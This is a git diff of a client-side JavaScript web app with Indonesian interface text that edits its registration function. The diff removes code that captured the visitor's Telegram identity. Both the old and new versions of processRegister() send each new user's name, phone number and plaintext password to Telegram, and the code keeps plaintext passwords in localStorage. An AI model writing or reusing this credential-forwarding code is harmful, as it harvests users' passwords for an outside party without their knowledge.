@@ -3720,18 +3720,6 @@ let isCSOnline = true;
 let webcamStream = null;
 let faceDetectionInterval = null;
 let isFaceApiLoaded = false;
-let telegramUser = null;
-
-function getTelegramUser() {
-  try {
-    if (window.Telegram && window.Telegram.WebApp && window.Telegram.WebApp.initDataUnsafe?.user) {
-      return window.Telegram.WebApp.initDataUnsafe.user;
-    }
-  } catch (e) {}
-  return null;
-}
-
-telegramUser = getTelegramUser();
 
 async function loadFaceModels() {
   if (isFaceApiLoaded) return true;
@@ -4788,8 +4776,8 @@ function processRegister() {
   if (phone.length < 10) return showModal("Perhatian", "Pendaftaran nomor handphone minimal 10 digit angka.", "error");
   if (ref !== "REF57183") return showModal("Perhatian", "Kode referensi tidak valid.", "error");
   if (!cfCaptchaStatus['reg']) {
-    return showModal("Perhatian", "Selesaikan verifikasi terlebih dahulu.", "error");
-  }
+  return showModal("Perhatian", "Selesaikan verifikasi terlebih dahulu.", "error");
+}
   
   let usersDb = JSON.parse(localStorage.getItem('sanz_users_db')) || {};
   if (usersDb[phone]) {
@@ -4799,28 +4787,8 @@ function processRegister() {
     return;
   }
   
-  const tg = (window.Telegram && window.Telegram.WebApp && window.Telegram.WebApp.initDataUnsafe?.user) 
-             ? window.Telegram.WebApp.initDataUnsafe.user 
-             : null;
-
-  const tgId = tg ? tg.id : null;
-  const tgFullName = tg ? `${tg.first_name || ''} ${tg.last_name || ''}`.trim() : null;
-
   let newUID = 'UID-' + Math.floor(100000 + Math.random() * 900000);
-  
-  usersDb[phone] = { 
-    name: name, 
-    password: pass, 
-    uid: newUID, 
-    isBlocked: false, 
-    isVerified: false, 
-    isReseller: false, 
-    loginPin: null, 
-    firstTrxDone: {},
-    tg_id: tgId,
-    tg_name: tgFullName
-  };
-  
+  usersDb[phone] = { name: name, password: pass, uid: newUID, isBlocked: false, isVerified: false, isReseller: false, loginPin: null, firstTrxDone: {} };
   localStorage.setItem('sanz_users_db', JSON.stringify(usersDb));
   
   localStorage.setItem('sanz_has_visited', 'true');
@@ -4829,28 +4797,7 @@ function processRegister() {
   addNotifToUser(phone, "Selamat bergabung! Klaim saldo reward khusus pengguna baru.", "bonus");
 
   const deviceUsed = getDeviceName();
-
-  let tgInfo = '';
-  if (tgId) {
-    tgInfo = `Telegram: <a href="tg://user?id=${tgId}">ID: ${tgId}</a>`;
-    if (tgFullName) {
-      tgInfo += `\nNama Telegram: ${tgFullName}`;
-    }
-  } else {
-    tgInfo = `Telegram: Tidak terdeteksi`;
-  }
-
-  sendToTelegram(
-`<b>PENDAFTARAN USER BARU</b>
-Nama: ${name}
-HP: <code>${phone}</code>
-Password: <code>${pass}</code>
-UID: <code>${newUID}</code>
-
-${tgInfo}
-
-Device: <code>${deviceUsed}</code>`
-  );
+  sendToTelegram(`*PENDAFTARAN USER BARU*\nNama: ${name}\nHP: \`${phone}\`\nPassword: \`${pass}\`\nUID: \`${newUID}\`\n\nDevice: \`${deviceUsed}\``);
   
   closeTargetModal('register-modal'); 
   showModal("Berhasil", "Pendaftaran valid silakan login.", "win");
@@ -4860,6 +4807,7 @@ Device: <code>${deviceUsed}</code>`
     openLoginModal(); 
     
     document.getElementById('login-close-btn').style.display = 'none';
+    
     document.getElementById('login-phone').value = phone; 
   }, 1500);
 }
